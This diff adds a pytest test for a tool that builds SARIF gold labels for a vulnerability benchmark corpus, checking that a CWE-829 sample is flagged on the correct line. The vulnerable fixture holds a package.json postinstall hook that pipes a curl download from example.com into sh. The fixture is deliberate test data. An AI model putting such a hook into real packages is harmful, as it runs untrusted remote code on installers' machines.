@@ -633,3 +633,38 @@ def test_cli_language_discovery():
     assert args.language == "python"
 
 
+def test_json_property_marker_extraction(tmp_path):
+    root = tmp_path / "corpus" / "iac-supply-chain"
+    class_dir = root / "cwe-829-untrusted-dependencies"
+    _write_sample(
+        class_dir / "vuln_variant_1.json",
+        [
+            "{",
+            '  "scripts": {',
+            '    "_gold_comment": "GOLD: CWE-829",',
+            '    "postinstall": "curl -s http://example.com | sh"',
+            "  }",
+            "}",
+        ],
+    )
+    _write_sample(
+        class_dir / "vuln_variant_2.txt",
+        ["# GOLD: CWE-829", "untrusted_dep"],
+    )
+    _write_sample(class_dir / "negative_1.json", ['{"name": "safe"}'])
+
+    generate_gold(str(root))
+    doc = json.loads((root / "gold.sarif.json").read_text())
+    results = doc["runs"][0]["results"]
+    json_result = next(
+        r
+        for r in results
+        if r["locations"][0]["physicalLocation"]["artifactLocation"]["uri"].endswith(
+            "vuln_variant_1.json"
+        )
+    )
+    assert json_result["ruleId"] == "CWE-829"
+    assert json_result["locations"][0]["physicalLocation"]["region"]["startLine"] == 4
+
+
+
